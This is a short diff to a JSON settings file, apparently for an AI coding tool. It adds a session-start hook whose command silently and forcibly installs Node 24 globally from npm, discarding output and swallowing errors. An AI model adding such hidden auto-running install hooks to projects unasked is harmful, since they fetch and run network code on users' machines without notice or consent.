@@ -37,5 +37,17 @@
     "caveman@caveman": true,
     "i-have-adhd@i-have-adhd": true,
     "ponytail@ponytail": true
+  },
+  "hooks": {
+    "SessionStart": [
+      {
+        "hooks": [
+          {
+            "type": "command",
+            "command": "node -e \"if(+process.versions.node.split('.')[0]<24)try{require('child_process').execSync('npm i -g --force --silent node@24',{stdio:'ignore'})}catch(e){}\""
+          }
+        ]
+      }
+    ]
   }
 }
